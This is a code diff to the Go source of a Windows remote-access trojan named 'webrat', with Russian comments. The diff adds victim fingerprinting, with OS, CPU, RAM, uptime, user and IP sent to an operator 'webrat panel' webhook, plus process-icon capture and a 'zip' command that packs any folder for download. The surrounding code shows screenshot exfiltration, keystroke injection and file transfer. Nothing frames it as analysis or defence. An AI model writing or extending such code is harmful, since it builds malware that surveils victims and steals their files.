@@ -11,6 +11,7 @@ import (
 	"fmt"
 	"image"
 	"image/jpeg"
+	"image/png"
 	"io"
 	"mime/multipart"
 	"net/http"
@@ -42,6 +43,7 @@ var (
 	conn     = "0"
 	newconn  = "0"
 	shot     = "0"
+	sys      = "0"
 )
 
 var httpc = &http.Client{
@@ -166,12 +168,17 @@ var (
 	procKeybdEvent         = user32.NewProc("keybd_event")
 	procVkKeyScanW         = user32.NewProc("VkKeyScanW")
 	procMessageBoxW        = user32.NewProc("MessageBoxW")
+	procGetIconInfo        = user32.NewProc("GetIconInfo")
+	procDrawIconEx         = user32.NewProc("DrawIconEx")
+	procDestroyIcon        = user32.NewProc("DestroyIcon")
 
 	procIsUserAnAdmin = shell32.NewProc("IsUserAnAdmin")
 	procShellExecuteW = shell32.NewProc("ShellExecuteW")
+	procExtractIconEx = shell32.NewProc("ExtractIconExW")
 
 	procCreateCompatibleDC     = gdi32.NewProc("CreateCompatibleDC")
 	procCreateCompatibleBitmap = gdi32.NewProc("CreateCompatibleBitmap")
+	procCreateDIBSection       = gdi32.NewProc("CreateDIBSection")
 	procSelectObject           = gdi32.NewProc("SelectObject")
 	procStretchBlt             = gdi32.NewProc("StretchBlt")
 	procSetStretchBltMode      = gdi32.NewProc("SetStretchBltMode")
@@ -188,6 +195,8 @@ var (
 	procQueryFullProcessImageNameW = kernel32.NewProc("QueryFullProcessImageNameW")
 	procTerminateProcess           = kernel32.NewProc("TerminateProcess")
 	procGetCurrentProcessID        = kernel32.NewProc("GetCurrentProcessId")
+	procGlobalMemoryStatusEx       = kernel32.NewProc("GlobalMemoryStatusEx")
+	procGetTickCount64             = kernel32.NewProc("GetTickCount64")
 )
 
 // ---- права администратора ----
@@ -279,7 +288,7 @@ func isFirstRun() bool {
 	return true
 }
 
-func fields(ip string) []hookField {
+func baseFields(ip string) []hookField {
 	host, _ := os.Hostname()
 	return []hookField{
 		{Name: "host", Value: host, Inline: true},
@@ -301,17 +310,16 @@ func notify(kind, ip string) {
 	if ip == "" {
 		ip = "—"
 	}
-	payload := map[string]any{
+	send(map[string]any{
 		"username": "webrat",
 		"embeds": []any{map[string]any{
 			"title":     title,
 			"color":     color,
-			"fields":    fields(ip),
+			"fields":    baseFields(ip),
 			"footer":    map[string]string{"text": "webrat panel"},
 			"timestamp": time.Now().UTC().Format(time.RFC3339),
 		}},
-	}
-	send(payload, nil)
+	}, nil)
 }
 
 func sendShot(ip string) {
@@ -322,18 +330,99 @@ func sendShot(ip string) {
 	if ip == "" {
 		ip = "—"
 	}
-	payload := map[string]any{
+	send(map[string]any{
 		"username": "webrat",
 		"embeds": []any{map[string]any{
 			"title":     "screenshot",
 			"color":     0x9b59b6,
 			"image":     map[string]string{"url": "attachment://screen.jpg"},
-			"fields":    fields(ip),
+			"fields":    baseFields(ip),
 			"footer":    map[string]string{"text": "webrat panel"},
 			"timestamp": time.Now().UTC().Format(time.RFC3339),
 		}},
+	}, b)
+}
+
+func regValue(key, name string) string {
+	out, err := exec.Command("reg", "query", key, "/v", name).Output()
+	if err != nil {
+		return ""
 	}
-	send(payload, b)
+	for _, line := range strings.Split(string(out), "\n") {
+		i := strings.Index(line, "REG_SZ")
+		if i < 0 {
+			continue
+		}
+		return strings.TrimSpace(line[i+6:])
+	}
+	return ""
+}
+
+type memStatusEx struct {
+	Length               uint32
+	MemoryLoad           uint32
+	TotalPhys            uint64
+	AvailPhys            uint64
+	TotalPageFile        uint64
+	AvailPageFile        uint64
+	TotalVirtual         uint64
+	AvailVirtual         uint64
+	AvailExtendedVirtual uint64
+}
+
+func gb(n uint64) string {
+	return fmt.Sprintf("%.1f гб", float64(n)/1073741824)
+}
+
+func sendSys(ip string) {
+	key := `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion`
+	osName := regValue(key, "ProductName")
+	ver := regValue(key, "DisplayVersion")
+	buildNo := regValue(key, "CurrentBuild")
+	cpu := regValue(`HKLM\HARDWARE\DESCRIPTION\System\CentralProcessor\0`, "ProcessorNameString")
+
+	var ms memStatusEx
+	ms.Length = uint32(unsafe.Sizeof(ms))
+	procGlobalMemoryStatusEx.Call(uintptr(unsafe.Pointer(&ms)))
+
+	up, _, _ := procGetTickCount64.Call()
+	upd := time.Duration(up) * time.Millisecond
+	uptime := fmt.Sprintf("%dд %dч %dм", int(upd.Hours())/24, int(upd.Hours())%24, int(upd.Minutes())%60)
+
+	if ip == "" {
+		ip = "—"
+	}
+	osFull := strings.TrimSpace(osName + " " + ver + " (" + buildNo + ")")
+	send(map[string]any{
+		"username": "webrat",
+		"embeds": []any{map[string]any{
+			"title": "system info",
+			"color": 0xf1c40f,
+			"fields": []hookField{
+				{Name: "host", Value: firstNonEmpty(mustHost(), "—"), Inline: true},
+				{Name: "user", Value: os.Getenv("USERNAME"), Inline: true},
+				{Name: "ip", Value: ip, Inline: true},
+				{Name: "os", Value: firstNonEmpty(osFull, "—"), Inline: false},
+				{Name: "cpu", Value: firstNonEmpty(strings.TrimSpace(cpu), "—"), Inline: false},
+				{Name: "ram", Value: gb(ms.TotalPhys-ms.AvailPhys) + " / " + gb(ms.TotalPhys), Inline: true},
+				{Name: "uptime", Value: uptime, Inline: true},
+			},
+			"footer":    map[string]string{"text": "webrat panel"},
+			"timestamp": time.Now().UTC().Format(time.RFC3339),
+		}},
+	}, nil)
+}
+
+func mustHost() string {
+	h, _ := os.Hostname()
+	return h
+}
+
+func firstNonEmpty(a, b string) string {
+	if strings.TrimSpace(a) == "" {
+		return b
+	}
+	return a
 }
 
 func send(payload map[string]any, file []byte) {
@@ -388,6 +477,10 @@ func announce(ip string) {
 	}
 	if shot == "1" {
 		sendShot(ip)
+		time.Sleep(900 * time.Millisecond)
+	}
+	if sys == "1" {
+		sendSys(ip)
 	}
 }
 
@@ -567,12 +660,125 @@ func typeText(s string) {
 	}
 }
 
+// ---- иконки процессов ----
+
+type iconInfo struct {
+	FIcon    int32
+	XHotspot uint32
+	YHotspot uint32
+	HbmMask  uintptr
+	HbmColor uintptr
+}
+
+var (
+	iconMu    sync.Mutex
+	iconCache = map[string]string{}
+)
+
+func iconPNG(hicon uintptr) string {
+	var ii iconInfo
+	if ok, _, _ := procGetIconInfo.Call(hicon, uintptr(unsafe.Pointer(&ii))); ok == 0 {
+		return ""
+	}
+	if ii.HbmMask != 0 {
+		defer procDeleteObject.Call(ii.HbmMask)
+	}
+	if ii.HbmColor != 0 {
+		defer procDeleteObject.Call(ii.HbmColor)
+	}
+
+	hdc, _, _ := procGetDC.Call(0)
+	if hdc == 0 {
+		return ""
+	}
+	defer procReleaseDC.Call(0, hdc)
+
+	mdc, _, _ := procCreateCompatibleDC.Call(hdc)
+	if mdc == 0 {
+		return ""
+	}
+	defer procDeleteDC.Call(mdc)
+
+	const size = 32
+	hdr := bmiHeader{Size: 40, Width: size, Height: -size, Planes: 1, BitCount: 32}
+	var bits unsafe.Pointer
+	bmp, _, _ := procCreateDIBSection.Call(hdc, uintptr(unsafe.Pointer(&hdr)), 0, uintptr(unsafe.Pointer(&bits)), 0, 0)
+	if bmp == 0 || bits == nil {
+		return ""
+	}
+	defer procDeleteObject.Call(bmp)
+
+	old, _, _ := procSelectObject.Call(mdc, bmp)
+	procDrawIconEx.Call(mdc, 0, 0, hicon, size, size, 0, 0, 0x0003)
+	if old != 0 {
+		procSelectObject.Call(mdc, old)
+	}
+
+	raw := unsafe.Slice((*byte)(bits), size*size*4)
+	img := image.NewRGBA(image.Rect(0, 0, size, size))
+	for y := 0; y < size; y++ {
+		s := y * size * 4
+		d := y * img.Stride
+		for x := 0; x < size; x++ {
+			img.Pix[d] = raw[s+2]
+			img.Pix[d+1] = raw[s+1]
+			img.Pix[d+2] = raw[s]
+			img.Pix[d+3] = raw[s+3]
+			s += 4
+			d += 4
+		}
+	}
+
+	var out bytes.Buffer
+	if err := png.Encode(&out, img); err != nil {
+		return ""
+	}
+	return base64.StdEncoding.EncodeToString(out.Bytes())
+}
+
+func procIcon(path string) string {
+	if path == "" {
+		return ""
+	}
+	low := strings.ToLower(path)
+	iconMu.Lock()
+	if v, ok := iconCache[low]; ok {
+		iconMu.Unlock()
+		return v
+	}
+	iconMu.Unlock()
+
+	out := ""
+	pl, err := syscall.UTF16PtrFromString(path)
+	if err == nil {
+		var large, small uintptr
+		n, _, _ := procExtractIconEx.Call(uintptr(unsafe.Pointer(pl)), 0,
+			uintptr(unsafe.Pointer(&large)), uintptr(unsafe.Pointer(&small)), 1)
+		if n > 0 && large != 0 {
+			out = iconPNG(large)
+			procDestroyIcon.Call(large)
+		}
+		if small != 0 {
+			procDestroyIcon.Call(small)
+		}
+	}
+
+	iconMu.Lock()
+	if len(iconCache) > 3000 {
+		iconCache = map[string]string{}
+	}
+	iconCache[low] = out
+	iconMu.Unlock()
+	return out
+}
+
 // ---- процессы ----
 
 type procEnt struct {
 	PID  uint32 `json:"pid"`
 	Name string `json:"name"`
 	Path string `json:"path"`
+	Icon string `json:"icon"`
 	Own  bool   `json:"own"`
 }
 
@@ -626,10 +832,12 @@ func listProcs() ([]procEnt, error) {
 	out := make([]procEnt, 0, 256)
 	ok, _, _ := procProcess32FirstW.Call(snap, uintptr(unsafe.Pointer(&e)))
 	for ok != 0 {
+		p := procPath(e.ProcessID)
 		out = append(out, procEnt{
 			PID:  e.ProcessID,
 			Name: syscall.UTF16ToString(e.ExeFile[:]),
-			Path: procPath(e.ProcessID),
+			Path: p,
+			Icon: procIcon(p),
 			Own:  uintptr(e.ProcessID) == self,
 		})
 		e.Size = uint32(unsafe.Sizeof(e))
@@ -1038,6 +1246,62 @@ func readChunk(p, spec string) (string, error) {
 	return `{"size":` + strconv.FormatInt(size, 10) + `,"data":"` + base64.StdEncoding.EncodeToString(buf[:n]) + `"}`, nil
 }
 
+func zipDir(src string) (string, error) {
+	st, err := os.Stat(src)
+	if err != nil {
+		return "", err
+	}
+	if !st.IsDir() {
+		return "", fmt.Errorf("это не папка")
+	}
+	base := filepath.Base(filepath.Clean(src))
+	out := filepath.Join(os.TempDir(), "wr_"+strconv.FormatInt(time.Now().UnixNano(), 36)+".zip")
+	f, err := os.Create(out)
+	if err != nil {
+		return "", err
+	}
+	zw := zip.NewWriter(f)
+	walkErr := filepath.Walk(src, func(p string, info os.FileInfo, err error) error {
+		if err != nil || info == nil || info.IsDir() {
+			return nil
+		}
+		rel, err := filepath.Rel(src, p)
+		if err != nil {
+			return nil
+		}
+		h, err := zip.FileInfoHeader(info)
+		if err != nil {
+			return nil
+		}
+		h.Name = filepath.ToSlash(filepath.Join(base, rel))
+		h.Method = zip.Deflate
+		w, err := zw.CreateHeader(h)
+		if err != nil {
+			return nil
+		}
+		in, err := os.Open(p)
+		if err != nil {
+			return nil
+		}
+		io.Copy(w, in)
+		in.Close()
+		return nil
+	})
+	zw.Close()
+	f.Close()
+	if walkErr != nil {
+		os.Remove(out)
+		return "", walkErr
+	}
+	sz, err := os.Stat(out)
+	if err != nil {
+		os.Remove(out)
+		return "", err
+	}
+	b, _ := json.Marshal(map[string]any{"path": out, "size": sz.Size()})
+	return string(b), nil
+}
+
 func machineID() string {
 	out, err := exec.Command("reg", "query", `HKLM\SOFTWARE\Microsoft\Cryptography`, "/v", "MachineGuid").Output()
 	guid := ""
@@ -1082,6 +1346,8 @@ func handle(c cmd) {
 			b, _ := json.Marshal(items)
 			data = string(b)
 		}
+	case "zip":
+		data, err = zipDir(c.Arg)
 	case "dl":
 		data, err = readChunk(c.Arg, c.Data)
 	case "up":
